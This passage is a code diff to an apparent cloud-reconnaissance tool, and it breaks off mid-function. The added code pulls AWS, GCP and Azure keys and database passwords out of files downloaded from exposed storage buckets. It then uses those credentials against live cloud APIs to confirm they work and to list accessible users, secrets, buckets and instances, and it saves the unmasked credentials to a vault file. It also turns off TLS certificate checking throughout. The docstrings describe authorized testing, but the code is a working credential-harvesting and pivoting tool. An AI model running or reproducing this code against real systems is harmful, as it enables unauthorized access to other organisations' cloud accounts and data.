+                    hit.setdefault('secret_findings', []).append(
+                        {'file': name, 'reason': reason, 'secrets': findings})
+                creds = self._assemble_credentials_from_file(output_path, f"{prov}:{label}/{name}")
+                if creds:
+                    if not hasattr(self, '_discovered_creds'):
+                        self._discovered_creds = []
+                    for c in creds:
+                        hit.setdefault('discovered_credentials', []).append(self._cred_redacted(c))
+                        self._discovered_creds.append(c)
+            time.sleep(0.5)
+        if len(sensitive) > 100:
+            self.print_warning(f"  {label}: retrieved first 100 of {len(sensitive)} interesting objects")
+        if downloaded:
+            self.print_success(f"  {label}: retrieved {downloaded} object(s) to {download_dir}")
+
+    def _parse_cloud_targets(self):
+        """Normalize --cloud-target URLs into provider descriptors once."""
+        if getattr(self, '_cloud_target_cache', None) is not None:
+            return self._cloud_target_cache
+        raw = getattr(self.args, 'cloud_target', None) if hasattr(self, 'args') else None
+        out = []
+        for u in (raw or []):
+            d = self._normalize_cloud_target(u)
+            if d:
+                out.append(d)
+            else:
+                self.print_warning(f"Could not parse cloud target: {u}")
+        self._cloud_target_cache = out
+        return out
+
+    def _run_cloud_targets(self, provider, result_key):
+        """Analyze explicit --cloud-target entries for one provider and store
+        results in the discovery result shape. Returns True when --cloud-target
+        was supplied, so the caller skips domain-driven discovery."""
+        raw = getattr(self.args, 'cloud_target', None) if hasattr(self, 'args') else None
+        if not raw:
+            return False
+        targets = [d for d in self._parse_cloud_targets() if d.get('provider') == provider]
+        found = []
+        for hit in targets:
+            label = hit.get('bucket') or f"{hit.get('account')}/{hit.get('container')}"
+            self.print_info(f"Targeting {provider}: {label}")
+            try:
+                if provider == 'azure':
+                    self._analyze_azure_storage_contents(hit)
+                elif provider == 'gcp':
+                    self._analyze_gcp_bucket_contents(hit)
+                else:
+                    self._analyze_s3_bucket_contents(hit)
+            except Exception as e:
+                self.print_error(f"  target analysis failed for {label}: {e}")
+            found.append(hit)
+        self.results[result_key] = {
+            'tested': len(targets), 'found': found, 'explicit_targets': True,
+            'public_count': len([h for h in found if h.get('status') == 'Public Read']),
+            'private_count': len([h for h in found if h.get('status') == 'Private (Exists)']),
+        }
+        if targets:
+            self.print_success(f"{provider}: analyzed {len(targets)} explicit target(s)")
+        return True
+
+    # -- cloud credential assembly (detected secrets -> replayable creds) -----
+
+    @staticmethod
+    def _make_cred(provider, kind, identifier, material, source, confidence="medium", note=""):
+        return {"provider": provider, "kind": kind, "identifier": identifier,
+                "material": material, "source": source, "confidence": confidence, "note": note}
+
+    def _cred_fingerprint(self, cred):
+        import hashlib
+        h = hashlib.sha256()
+        h.update((cred.get("kind", "") + "|" + cred.get("identifier", "") + "|" +
+                  json.dumps(cred.get("material", {}), sort_keys=True)).encode())
+        return h.hexdigest()[:16]
+
+    def _cred_redacted(self, cred):
+        out = dict(cred)
+        out["material"] = {k: self._mask_secret(v) for k, v in cred.get("material", {}).items()}
+        out["fingerprint"] = self._cred_fingerprint(cred)
+        return out
+
+    def _assemble_credentials_from_file(self, path, source):
+        """Read a downloaded object and assemble replayable credentials from it."""
+        try:
+            p = Path(path)
+            if not p.exists() or p.stat().st_size == 0 or p.stat().st_size > 5 * 1024 * 1024:
+                return []
+            raw = p.read_bytes()
+            if b"\x00" in raw[:4096]:
+                return []
+            content = raw.decode("utf-8", errors="ignore")
+        except Exception:
+            return []
+        return self._assemble_credentials(content, source)
+
+    def _assemble_credentials(self, content, source):
+        """Parse content into replayable credentials. Best-effort, fail-soft,
+        de-duplicated by fingerprint."""
+        creds = []
+        creds += self._assemble_aws(content, source)
+        creds += self._assemble_gcp(content, source)
+        creds += self._assemble_azure(content, source)
+        creds += self._assemble_db_urls(content, source)
+        seen, out = set(), []
+        for c in creds:
+            fp = self._cred_fingerprint(c)
+            if fp not in seen:
+                seen.add(fp)
+                out.append(c)
+        return out
+
+    def _assemble_aws(self, content, source):
+        out = []
+        lines = content.splitlines()
+        akid_re = re.compile(r"(?<![A-Z0-9])((?:AKIA|ASIA)[0-9A-Z]{16})(?![A-Z0-9])")
+        secret_re = re.compile(r"(?i)aws_secret_access_key\s*[=:]\s*[\"']?([A-Za-z0-9/+=]{40})[\"']?")
+        loose_re = re.compile(r"(?<![A-Za-z0-9/+=])([A-Za-z0-9/+=]{40})(?![A-Za-z0-9/+=])")
+        akids = [(i, m.group(1)) for i, ln in enumerate(lines) for m in akid_re.finditer(ln)]
+        if not akids:
+            return out
+        labeled = [(i, m.group(1)) for i, ln in enumerate(lines) for m in secret_re.finditer(ln)]
+        used = set()
+        for li, akid in akids:
+            secret = token = None
+            best = None
+            for si, sval in labeled:
+                if (si, sval) in used:
+                    continue
+                dist = abs(si - li)
+                if dist <= 8 and (best is None or dist < best[0]):
+                    best = (dist, si, sval)
+            if best:
+                secret = best[2]
+                used.add((best[1], best[2]))
+            else:
+                window = "\n".join(lines[max(0, li - 2): li + 6])
+                cand = [c for c in loose_re.findall(window) if not c.startswith(("AKIA", "ASIA"))]
+                if cand:
+                    secret = cand[0]
+            if akid.startswith("ASIA"):
+                tok_m = re.search(r"(?i)aws_session_token\s*[=:]\s*[\"']?([A-Za-z0-9/+=]{100,})[\"']?", content)
+                if tok_m:
+                    token = tok_m.group(1)
+            material = {"aws_access_key_id": akid}
+            conf = "low"
+            if secret:
+                material["aws_secret_access_key"] = secret
+                conf = "high"
+            if token:
+                material["aws_session_token"] = token
+            out.append(self._make_cred("aws", "aws_key_pair", akid, material, source, conf,
+                                       "" if secret else "access key found without a paired secret"))
+        return out
+
+    def _assemble_gcp(self, content, source):
+        out = []
+        if '"service_account"' not in content:
+            return out
+        for m in re.finditer(r"\{", content):
+            start = m.start()
+            depth, end = 0, None
+            for i in range(start, min(len(content), start + 8000)):
+                if content[i] == "{":
+                    depth += 1
+                elif content[i] == "}":
+                    depth -= 1
+                    if depth == 0:
+                        end = i + 1
+                        break
+            if end is None:
+                continue
+            blob = content[start:end]
+            if '"service_account"' not in blob or '"private_key"' not in blob:
+                continue
+            try:
+                obj = json.loads(blob)
+            except Exception:
+                continue
+            if obj.get("type") != "service_account" or not obj.get("private_key"):
+                continue
+            out.append(self._make_cred(
+                "gcp", "gcp_sa_json",
+                obj.get("client_email", obj.get("project_id", "unknown")),
+                {"client_email": obj.get("client_email", ""), "private_key": obj.get("private_key", ""),
+                 "token_uri": obj.get("token_uri", "https://oauth2.googleapis.com/token"),
+                 "project_id": obj.get("project_id", ""), "private_key_id": obj.get("private_key_id", "")},
+                source, "high"))
+            break
+        return out
+
+    def _assemble_azure(self, content, source):
+        out = []
+        for m in re.finditer(r"(?i)AccountName=([^;]+);AccountKey=([A-Za-z0-9/+]{80,}==?)", content):
+            out.append(self._make_cred(
+                "azure", "azure_storage_key", m.group(1).strip(),
+                {"account_name": m.group(1).strip(), "account_key": m.group(2).strip()}, source, "high"))
+        for m in re.finditer(r"https?://([a-z0-9]+)\.blob\.core\.windows\.net/[^\s\"']*\?([^\s\"']*sig=[^\s\"']+)",
+                             content, re.IGNORECASE):
+            out.append(self._make_cred(
+                "azure", "azure_sas", m.group(1),
+                {"account_name": m.group(1), "sas": m.group(2)}, source, "medium"))
+        tid = re.search(r"(?i)tenant[_-]?id[\"'\s:=]+([0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12})", content)
+        cid = re.search(r"(?i)client[_-]?id[\"'\s:=]+([0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12})", content)
+        csec = re.search(r"(?i)client[_-]?secret[\"'\s:=]+[\"']?([A-Za-z0-9._~\-]{20,})[\"']?", content)
+        if cid and csec:
+            out.append(self._make_cred(
+                "azure", "azure_app", cid.group(1),
+                {"tenant_id": tid.group(1) if tid else "", "client_id": cid.group(1),
+                 "client_secret": csec.group(1)}, source,
+                "medium" if tid else "low",
+                "" if tid else "app client id+secret found without a tenant id"))
+        return out
+
+    def _assemble_db_urls(self, content, source):
+        from urllib.parse import urlparse
+        out = []
+        for m in re.finditer(self.SENSITIVE_PATTERNS["database_url"], content):
+            url = m.group(0)
+            try:
+                parsed = urlparse(url)
+                out.append(self._make_cred(
+                    "generic", "db_url", f"{parsed.scheme}://{parsed.hostname}",
+                    {"url": url, "username": parsed.username or "", "password": parsed.password or ""},
+                    source, "high", "database URL with embedded credentials; not auto-pivoted"))
+            except Exception:
+                continue
+        return out
+
+    # -- cloud credential pivot (validate + read-only enumerate) --------------
+
+    def cloud_credential_pivot(self):
+        """Validate assembled cloud credentials and enumerate the read-only
+        access they grant. Default depth is validate plus read-only enumeration;
+        nothing here writes to, modifies, or deletes a target resource. Full
+        material is written to a 0600 vault for reuse during the engagement and
+        is the operator's to destroy when testing is complete."""
+        all_creds = getattr(self, "_discovered_creds", [])
+        pivoted = getattr(self, "_pivoted_fps", set())
+        fresh, seen = [], set()
+        for c in all_creds:
+            fp = self._cred_fingerprint(c)
+            if fp in pivoted or fp in seen:
+                continue
+            seen.add(fp)
+            fresh.append(c)
+        self.results["discovered_credentials"] = [self._cred_redacted(c) for c in fresh]
+        if not fresh:
+            self.results.setdefault("credential_pivots", [])
+            return
+        self.print_section("CLOUD CREDENTIAL PIVOT (validate + read-only enumerate)")
+        self.print_warning(f"Assembled {len(fresh)} usable credential(s) from exposed content")
+        pivots = []
+        for c in fresh:
+            self.print_info(f"pivoting {c['kind']}: {c.get('identifier', '')}")
+            res = self._pivot_credential(c)
+            res["fingerprint"] = self._cred_fingerprint(c)
+            pivots.append(res)
+            pivoted.add(res["fingerprint"])
+        self._pivoted_fps = pivoted
+        self.results["credential_pivots"] = pivots
+        self._write_credential_vault()
+        valid = sum(1 for p in pivots if p.get("valid") is True)
+        self.print_success(f"pivots: {valid} valid / {len(pivots)} attempted")
+
+    def _write_credential_vault(self):
+        """Write all assembled credentials, unmasked, to a 0600 vault for reuse."""
+        import stat as _stat
+        creds = getattr(self, "_discovered_creds", [])
+        if not creds:
+            return None
+        seen, entries = set(), []
+        for c in creds:
+            fp = self._cred_fingerprint(c)
+            if fp not in seen:
+                seen.add(fp)
+                entries.append(dict(c, fingerprint=fp))
+        vault = self.output_dir / "cloud_credentials.vault.json"
+        try:
+            with open(vault, "w") as fh:
+                json.dump(entries, fh, indent=2, default=str)
+            os.chmod(vault, _stat.S_IRUSR | _stat.S_IWUSR)
+            self.print_warning(f"UNMASKED credential material written to {vault} (mode 0600) - destroy when testing is complete")
+        except OSError as e:
+            self.print_error(f"vault write failed: {e}")
+        return vault
+
+    def _pivot_credential(self, cred):
+        result = {"kind": cred["kind"], "identifier": cred.get("identifier", ""),
+                  "valid": None, "status": "", "access": {}, "depth": "enum"}
+        try:
+            kind = cred["kind"]
+            if kind == "aws_key_pair":
+                self._pivot_aws(cred, result)
+            elif kind == "gcp_sa_json":
+                self._pivot_gcp(cred, result)
+            elif kind == "azure_storage_key":
+                self._pivot_azure_storage(cred, result)
+            elif kind == "azure_app":
+                self._pivot_azure_app(cred, result)
+            else:
+                result["status"] = "no pivot handler for this credential kind"
+        except Exception as e:
+            result["status"] = f"pivot error: {e}"
+            result["valid"] = None
+        time.sleep(1.0)
+        return result
+
+    def _pivot_aws(self, cred, result):
+        mat = cred["material"]
+        if "aws_secret_access_key" not in mat:
+            result["status"] = "no secret key paired; cannot validate"
+            return
+        import boto3
+        from botocore.config import Config
+        from botocore.exceptions import ClientError
+        cfg = Config(retries={"max_attempts": 3, "mode": "standard"})
+        session = boto3.Session(
+            aws_access_key_id=mat["aws_access_key_id"],
+            aws_secret_access_key=mat["aws_secret_access_key"],
+            aws_session_token=mat.get("aws_session_token") or None)
+        try:
+            ident = session.client("sts", config=cfg).get_caller_identity()
+        except ClientError as e:
+            result["valid"] = False
+            result["status"] = e.response["Error"].get("Code", "InvalidClientTokenId")
+            self.print_warning(f"  AWS cred invalid: {result['status']}")
+            return
+        result["valid"] = True
+        result["status"] = "VALID"
+        result["access"]["identity"] = {"account": ident.get("Account"), "arn": ident.get("Arn"),
+                                        "user_id": ident.get("UserId")}
+        self.print_warning(f"  AWS VALID: {ident.get('Arn')} (account {ident.get('Account')})")
+        self._pivot_aws_enum(session, cfg, result)
+
+    def _pivot_aws_enum(self, session, cfg, result):
+        from botocore.exceptions import ClientError
+        acc = result["access"]
+        try:
+            iam = session.client("iam", config=cfg)
+            arn = acc["identity"]["arn"]
+            if ":user/" in arn:
+                uname = arn.split("/")[-1]
+                attached = iam.list_attached_user_policies(UserName=uname).get("AttachedPolicies", [])
+                inline = iam.list_user_policies(UserName=uname).get("PolicyNames", [])
+                groups = [g["GroupName"] for g in iam.list_groups_for_user(UserName=uname).get("Groups", [])]
+                acc["iam_user"] = {"attached_policies": [p["PolicyName"] for p in attached],
+                                   "inline_policies": inline, "groups": groups}
+            try:
+                acc["account_aliases"] = iam.list_account_aliases().get("AccountAliases", [])
+            except ClientError:
+                pass
+        except ClientError as e:
+            acc["iam"] = f"denied/error: {e.response['Error'].get('Code')}"
+        probes = {
+            "s3": lambda c: [b["Name"] for b in c.list_buckets().get("Buckets", [])],
+            "ec2": lambda c: sum(len(r["Instances"]) for r in c.describe_instances(MaxResults=50).get("Reservations", [])),
+            "rds": lambda c: len(c.describe_db_instances().get("DBInstances", [])),
+            "lambda": lambda c: len(c.list_functions().get("Functions", [])),
+            "secretsmanager": lambda c: len(c.list_secrets(MaxResults=100).get("SecretList", [])),
+            "dynamodb": lambda c: len(c.list_tables().get("TableNames", [])),
+            "iam_users": lambda c: len(c.list_users().get("Users", [])),
+        }
+        reachable = {}
+        for label, fn in probes.items():
+            svc = "iam" if label == "iam_users" else label
+            try:
+                client = session.client(svc, region_name="us-east-1", config=cfg)
+                val = fn(client)
+                reachable[label] = val
+                self.print_info(f"    read access: {label} -> {val}")
+            except ClientError as e:
+                reachable[label] = f"denied: {e.response['Error'].get('Code')}"
+            except Exception as e:
+                reachable[label] = f"error: {type(e).__name__}"
+        acc["read_enumeration"] = reachable
+
+    def _pivot_gcp(self, cred, result):
+        token = self._gcp_token(cred)
+        if not token:
+            result["valid"] = False
+            result["status"] = "could not mint access token from service account key"
+            self.print_warning("  GCP service-account key did not yield a token")
+            return
+        result["valid"] = True
+        result["status"] = "VALID"
+        self.print_warning(f"  GCP VALID: {cred.get('identifier', '')}")
+        acc = result["access"]
+        headers = {"Authorization": f"Bearer {token}"}
+        project = cred["material"].get("project_id", "")
+        if project:
+            try:
+                r = self.session.get(f"https://storage.googleapis.com/storage/v1/b?project={project}",
+                                     headers=headers, timeout=15, verify=False)
+                if r.status_code == 200:
+                    acc["storage_buckets"] = [b["name"] for b in r.json().get("items", [])]
+                    self.print_info(f"    read access: storage buckets -> {len(acc['storage_buckets'])}")
+                else:
+                    acc["storage_buckets"] = f"HTTP {r.status_code}"
+            except Exception as e:
+                acc["storage_buckets"] = f"error: {e}"
+        try:
+            r = self.session.get("https://cloudresourcemanager.googleapis.com/v1/projects",
+                                 headers=headers, timeout=15, verify=False)
+            if r.status_code == 200:
+                acc["projects"] = [p["projectId"] for p in r.json().get("projects", [])]
+                self.print_info(f"    read access: projects -> {len(acc['projects'])}")
+        except Exception:
+            pass
+
+    def _gcp_token(self, cred):
+        import time as _t
+        mat = cred["material"]
+        now = int(_t.time())
+        claims = {"iss": mat["client_email"],
+                  "scope": "https://www.googleapis.com/auth/cloud-platform.read-only",
+                  "aud": mat.get("token_uri", "https://oauth2.googleapis.com/token"),
+                  "iat": now, "exp": now + 3600}
+        assertion = None
+        try:
+            import jwt
+            assertion = jwt.encode(claims, mat["private_key"], algorithm="RS256")
+        except Exception:
+            try:
+                assertion = self._manual_rs256(claims, mat["private_key"])
+            except Exception:
+                return None
+        try:
+            r = self.session.post(mat.get("token_uri", "https://oauth2.googleapis.com/token"),
+                                  data={"grant_type": "urn:ietf:params:oauth:grant-type:jwt-bearer",
+                                        "assertion": assertion}, timeout=15, verify=False)
+            if r.status_code == 200:
+                return r.json().get("access_token")
+        except Exception:
+            return None
+        return None
+
+    @staticmethod
+    def _manual_rs256(claims, private_key_pem):
+        from cryptography.hazmat.primitives import hashes, serialization
+        from cryptography.hazmat.primitives.asymmetric import padding
+
+        def b64(d):
+            return base64.urlsafe_b64encode(d).rstrip(b"=").decode()
+        header = b64(json.dumps({"alg": "RS256", "typ": "JWT"}).encode())
+        payload = b64(json.dumps(claims).encode())
+        signing_input = f"{header}.{payload}".encode()
+        key = serialization.load_pem_private_key(private_key_pem.encode(), password=None)
+        sig = key.sign(signing_input, padding.PKCS1v15(), hashes.SHA256())
+        return f"{header}.{payload}.{b64(sig)}"
+
+    def _pivot_azure_storage(self, cred, result):
+        account = cred["material"]["account_name"]
+        key = cred["material"]["account_key"]
+        try:
+            ok, containers = self._azure_list_containers(account, key)
+        except Exception as e:
+            result["status"] = f"error: {e}"
+            return
+        if not ok:
+            result["valid"] = False
+            result["status"] = "key rejected or account unreachable"
+            self.print_warning(f"  Azure storage key invalid for {account}")
+            return
+        result["valid"] = True
+        result["status"] = "VALID"
+        result["access"]["containers"] = containers
+        self.print_warning(f"  Azure storage VALID: {account} ({len(containers)} containers)")
+
+    def _azure_list_containers(self, account, key):
+        import hmac, hashlib
+        from email.utils import formatdate
+        date = formatdate(timeval=None, localtime=False, usegmt=True)
+        canonical = ("GET\n\n\n\n\n\n\n\n\n\n\n\nx-ms-date:%s\nx-ms-version:2021-08-06\n/%s/\ncomp:list"
+                     % (date, account))
+        try:
+            decoded = base64.b64decode(key)
+        except Exception:
+            return (False, [])
+        sig = base64.b64encode(hmac.new(decoded, canonical.encode("utf-8"), hashlib.sha256).digest()).decode()
+        headers = {"x-ms-date": date, "x-ms-version": "2021-08-06",
+                   "Authorization": f"SharedKey {account}:{sig}"}
+        url = f"https://{account}.blob.core.windows.net/?comp=list"
+        r = self.session.get(url, headers=headers, timeout=15, verify=False)
+        if r.status_code != 200:
+            return (False, [])
+        return (True, re.findall(r"<Name>([^<]+)</Name>", r.text))
+
+    def _pivot_azure_app(self, cred, result):
+        mat = cred["material"]
+        tenant = mat.get("tenant_id")
+        if not tenant:
+            result["status"] = "no tenant id; cannot pivot app credential"
+            return
+        try:
+            r = self.session.post(
+                f"https://login.microsoftonline.com/{tenant}/oauth2/v2.0/token",
+                data={"grant_type": "client_credentials", "client_id": mat["client_id"],
+                      "client_secret": mat["client_secret"],
+                      "scope": "https://graph.microsoft.com/.default"}, timeout=15, verify=False)
+        except Exception as e:
+            result["status"] = f"error: {e}"
+            return
+        if r.status_code != 200:
+            result["valid"] = False
+            try:
+                result["status"] = r.json().get("error", f"HTTP {r.status_code}")
+            except Exception:
+                result["status"] = f"HTTP {r.status_code}"
+            self.print_warning(f"  Azure app cred rejected: {result['status']}")
+            return
+        token = r.json().get("access_token")
+        result["valid"] = True
+        result["status"] = "VALID"
+        self.print_warning(f"  Azure app VALID: client {mat['client_id']}")
+        if not token:
+            return
+        headers = {"Authorization": f"Bearer {token}"}
+        for label, url in (("organization", "https://graph.microsoft.com/v1.0/organization"),
+                           ("users_count", "https://graph.microsoft.com/v1.0/users?$top=1&$count=true")):
+            try:
+                g = self.session.get(url, headers={**headers, "ConsistencyLevel": "eventual"},
+                                     timeout=15, verify=False)
+                result["access"][label] = g.status_code if g.status_code != 200 else "readable"
+            except Exception:
+                pass
+
     def s3_bucket_enumeration(self):
                 """Perform S3 bucket enumeration with checkpoint support"""
                 self.print_section("S3 BUCKET ENUMERATION")
+
+                if self._run_cloud_targets('s3', 's3_buckets'):
+                    return
 
                 # Get resume data if available
                 resume_data = self.get_resume_data('s3_bucket_enumeration')
@@ -6444,6 +7339,8 @@ class ReconAutomation:
                 for affix in common_affixes:
                     bucket_candidates.add(f"{company_name}-{affix}")
                     bucket_candidates.add(f"{affix}-{company_name}")
+                    bucket_candidates.add(f"{company_name}{affix}")
+                    bucket_candidates.add(f"{affix}{company_name}")
 
                 # Clean and limit bucket list
                 bucket_candidates = [b.lower().strip() for b in bucket_candidates
@@ -6555,6 +7452,7 @@ class ReconAutomation:
                         return {
                             'bucket': bucket_name,
                             'url': url,
+                            'object_base': url.rstrip('/'),
                             'status': 'Public Read',
                             'response_length': len(response.content)
                         }
@@ -6577,200 +7475,21 @@ class ReconAutomation:
             return None
 
     def _analyze_s3_bucket_contents(self, bucket_info: Dict[str, Any]):
-                """Analyze S3 bucket contents and download sensitive files only"""
-                bucket_name = bucket_info.get('bucket', 'unknown')
-                bucket_url = bucket_info.get('url', '')
-
-                self.print_info(f"Fetching bucket listing from: {bucket_url}")
-
-                try:
-                    response = self.session.get(bucket_url, timeout=10, verify=False)
-                    self.print_info(f"Response status: {response.status_code}")
-
-                    if response.status_code != 200:
-                        self.print_warning(f"Cannot list bucket contents (status {response.status_code})")
-                        return
-
-                    content = response.text
-                    self.print_info(f"Response length: {len(content)} bytes")
-
-                    files = []
-
-                    # Parse XML listing
-                    import xml.etree.ElementTree as ET
-                    try:
-                        root = ET.fromstring(content)
-
-                        # Try S3 namespace
-                        for contents in root.findall('.//{http://s3.amazonaws.com/doc/2006-03-01/}Contents'):
-                            key = contents.find('{http://s3.amazonaws.com/doc/2006-03-01/}Key')
-                            size = contents.find('{http://s3.amazonaws.com/doc/2006-03-01/}Size')
-                            modified = contents.find('{http://s3.amazonaws.com/doc/2006-03-01/}LastModified')
-
-                            if key is not None:
-                                file_url = f"https://{bucket_name}.s3.amazonaws.com/{key.text}"
-                                files.append({
-                                    'key': key.text,
-                                    'size': int(size.text) if size is not None else 0,
-                                    'last_modified': modified.text if modified is not None else 'Unknown',
-                                    'url': file_url
-                                })
-
-                        # Try without namespace if nothing found
-                        if not files:
-                            for contents in root.findall('.//Contents'):
-                                key = contents.find('Key')
-                                size = contents.find('Size')
-                                modified = contents.find('LastModified')
-
-                                if key is not None:
-                                    file_url = f"https://{bucket_name}.s3.amazonaws.com/{key.text}"
-                                    files.append({
-                                        'key': key.text,
-                                        'size': int(size.text) if size is not None else 0,
-                                        'last_modified': modified.text if modified is not None else 'Unknown',
-                                        'url': file_url
-                                    })
-
-                    except ET.ParseError as e:
-                        self.print_warning(f"XML parsing failed: {e}")
-                        # Fallback regex
-                        keys = re.findall(r'<Key>([^<]+)</Key>', content)
-                        self.print_info(f"Regex found {len(keys)} keys")
-                        for k in keys:
-                            file_url = f"https://{bucket_name}.s3.amazonaws.com/{k}"
-                            files.append({'key': k, 'size': 0, 'last_modified': 'Unknown', 'url': file_url})
-
-                    bucket_info['files'] = files
-                    bucket_info['file_count'] = len(files)
-
-                    if not files:
-                        self.print_warning(f"  No files found in bucket (may be empty or misconfigured)")
-                        self.print_info(f"  Response preview: {content[:500]}")
-                        return
-
-                    total_size = sum(f['size'] for f in files) / 1024  # KB
-                    self.print_success(f"  Found {len(files)} files ({total_size:.1f}KB total)")
-
-                    # Filter files by sensitivity using inline logic
-                    sensitive_files = []
-                    excluded_files = []
-
-                    # Define exclusion and interest patterns
-                    exclude_extensions = {'.jpg', '.jpeg', '.png', '.gif', '.bmp', '.svg', '.webp', '.ico',
-                                        '.tiff', '.tif', '.heic', '.heif', '.mp4', '.mp3', '.avi', '.mov',
-                                        '.wav', '.flac', '.woff', '.woff2', '.ttf', '.eot', '.otf'}
-
-                    high_interest_extensions = {'.env', '.config', '.conf', '.cfg', '.ini', '.yaml', '.yml',
-                                            '.key', '.pem', '.p12', '.pfx', '.cer', '.crt', '.ppk',
-                                            '.keystore', '.jks', '.kdbx', '.sql', '.db', '.sqlite',
-                                            '.bak', '.backup', '.old'}
-
-                    medium_interest_extensions = {'.json', '.xml', '.properties', '.log', '.txt', '.csv',
-                                                '.xlsx', '.xls', '.doc', '.docx', '.pdf', '.pcap', '.cap',
-                                                '.py', '.js', '.php', '.sh', '.bash', '.ps1', '.bat'}
-
-                    sensitive_keywords = ['password', 'passwd', 'secret', 'credential', 'apikey', 'api_key',
-                                        'private', 'confidential', 'backup', 'dump', 'export', 'users',
-                                        'accounts', 'token', 'auth', 'config', 'settings', 'id_rsa',
-                                        'wallet', 'shadow', 'htpasswd']
-
-                    for f in files:
-                        filename_lower = f['key'].lower()
-                        is_sensitive = False
-                        reason = 'EXCLUDED'
-
-                        # Check if excluded
-                        if any(filename_lower.endswith(ext) for ext in exclude_extensions):
-                            excluded_files.append(f)
-                            continue
-
-                        # Check high interest extensions
-                        for ext in high_interest_extensions:
-                            if filename_lower.endswith(ext):
-                                is_sensitive = True
-                                reason = f'HIGH: {ext} file'
-                                break
-
-                        # Check sensitive keywords in filename
-                        if not is_sensitive:
-                            for keyword in sensitive_keywords:
-                                if keyword in filename_lower:
-                                    is_sensitive = True
-                                    reason = f'HIGH: Contains "{keyword}"'
-                                    break
-
-                        # Check medium interest extensions
-                        if not is_sensitive:
-                            for ext in medium_interest_extensions:
-                                if filename_lower.endswith(ext):
-                                    is_sensitive = True
-                                    reason = f'MEDIUM: {ext} file'
-                                    break
-
-                        # If still not categorized, include as unknown (might be interesting)
-                        if not is_sensitive and not any(filename_lower.endswith(ext) for ext in exclude_extensions):
-                            is_sensitive = True
-                            reason = 'UNKNOWN: Unknown file type'
-
-                        if is_sensitive:
-                            sensitive_files.append((f, reason))
-                        else:
-                            excluded_files.append(f)
-
-                    self.print_info(f"  Files breakdown: {len(sensitive_files)} sensitive/interesting, {len(excluded_files)} excluded")
-
-                    if not sensitive_files:
-                        self.print_warning(f"  No sensitive files identified for download")
-                        return
-
-                    # Show what we're downloading and why
-                    self.print_info(f"  Files identified for download:")
-                    for f, reason in sensitive_files[:10]:
-                        self.print_info(f"    - {f['key']} ({f['size']/1024:.1f}KB) - {reason}")
-                    if len(sensitive_files) > 10:
-                        self.print_info(f"    ... and {len(sensitive_files)-10} more")
-
-                    # Create download directory
-                    download_dir = self.output_dir / 's3_downloads' / bucket_name
-                    download_dir.mkdir(parents=True, exist_ok=True)
-                    self.print_info(f"  Download directory: {download_dir}")
-
-                    # Download sensitive files only (limit to first 100 sensitive files and 10MB each)
-                    downloaded_count = 0
-                    for f, reason in sensitive_files[:100]:
-                        file_name = f['key'].split('/')[-1]
-                        if not file_name:  # Skip directories
-                            continue
-
-                        output_path = download_dir / file_name
-                        self.print_info(f"    Downloading: {f['key']} ({f['size']/1024:.1f}KB) - {reason}")
-
-                        if self._download_file(f['url'], output_path):
-                            downloaded_count += 1
-                            self.print_success(f"      Saved to: {output_path}")
-                            hits = self._scan_file_for_secrets(output_path, f"s3:{bucket_name}/{f['key']}")
-                            if hits:
-                                bucket_info.setdefault('secret_findings', []).append({'file': f['key'], 'secrets': hits})
-
-                        time.sleep(0.5)  # Rate limiting
-
-                    if len(sensitive_files) > 100:
-                        self.print_warning(f"    Only downloaded first 100 files (total sensitive: {len(sensitive_files)})")
-
-                    if downloaded_count > 0:
-                        self.print_success(f"  Downloaded {downloaded_count} sensitive files to {download_dir}")
-                    else:
-                        self.print_warning(f"  No files were downloaded (check permissions or size limits)")
-
-                except Exception as e:
-                    self.print_error(f"Error analyzing bucket {bucket_name}: {e}")
-                    import traceback
-                    traceback.print_exc()
+        """List an S3 (or S3-clone) bucket with pagination, then retrieve and scan."""
+        bucket_name = bucket_info.get('bucket', 'unknown')
+        bucket_url = bucket_info.get('url', '')
+        object_base = bucket_info.get('object_base') or bucket_url.rstrip('/')
+        self.print_info(f"Listing s3:{bucket_name} from {bucket_url}")
+        files = self._list_s3_like(bucket_url, object_base=object_base)
+        bucket_info['files'] = files
+        self._retrieve_and_scan_objects(bucket_info, files, 's3', bucket_name)
 
     def azure_storage_enumeration(self):
                 """Enumerate Azure Blob Storage containers with checkpoint support"""
                 self.print_section("AZURE STORAGE ENUMERATION")
+
+                if self._run_cloud_targets('azure', 'azure_storage'):
+                    return
 
                 # Get resume data if available
                 resume_data = self.get_resume_data('azure_storage_enumeration')
@@ -6928,6 +7647,7 @@ class ReconAutomation:
                                 'account': account_name,
                                 'container': container,
                                 'url': url,
+                                'object_base': f"https://{account_name}.blob.core.windows.net/{container}",
                                 'status': 'Public Read',
                                 'response_length': len(response.content)
                             }
@@ -6948,118 +7668,21 @@ class ReconAutomation:
             return None
 
     def _analyze_azure_storage_contents(self, storage_info: Dict[str, Any]):
-                """Analyze Azure storage container contents"""
-                account_name = storage_info.get('account', 'unknown')
-                container = storage_info.get('container', 'unknown')
-                storage_url = storage_info.get('url', '')
-
-                self.print_info(f"Fetching container listing from: {storage_url}")
-
-                try:
-                    response = self.session.get(storage_url, timeout=10, verify=False)
-                    self.print_info(f"Response status: {response.status_code}")
-
-                    if response.status_code != 200:
-                        self.print_warning(f"Cannot list container contents (status {response.status_code})")
-                        return
-
-                    content = response.text
-                    self.print_info(f"Response length: {len(content)} bytes")
-                    files = []
-
-                    # Parse Azure XML listing
-                    import xml.etree.ElementTree as ET
-                    try:
-                        root = ET.fromstring(content)
-
-                        # Azure uses different namespace
-                        for blob in root.findall('.//{http://schemas.microsoft.com/ado/2007/08/dataservices}Name'):
-                            file_url = f"https://{account_name}.blob.core.windows.net/{container}/{blob.text}"
-                            file_info = {
-                                'name': blob.text,
-                                'url': file_url
-                            }
-                            files.append(file_info)
-
-                        # Also try without namespace
-                        if not files:
-                            for blob in root.findall('.//Name'):
-                                file_url = f"https://{account_name}.blob.core.windows.net/{container}/{blob.text}"
-                                file_info = {
-                                    'name': blob.text,
-                                    'url': file_url
-                                }
-                                files.append(file_info)
-
-                    except ET.ParseError as e:
-                        self.print_warning(f"XML parsing failed: {e}")
-                        # Fallback regex parsing
-                        names = re.findall(r'<Name>([^<]+)</Name>', content)
-                        self.print_info(f"Regex found {len(names)} names")
-                        for name in names:
-                            file_url = f"https://{account_name}.blob.core.windows.net/{container}/{name}"
-                            files.append({
-                                'name': name,
-                                'url': file_url
-                            })
-
-                    storage_info['files'] = files
-                    storage_info['file_count'] = len(files)
-
-                    if not files:
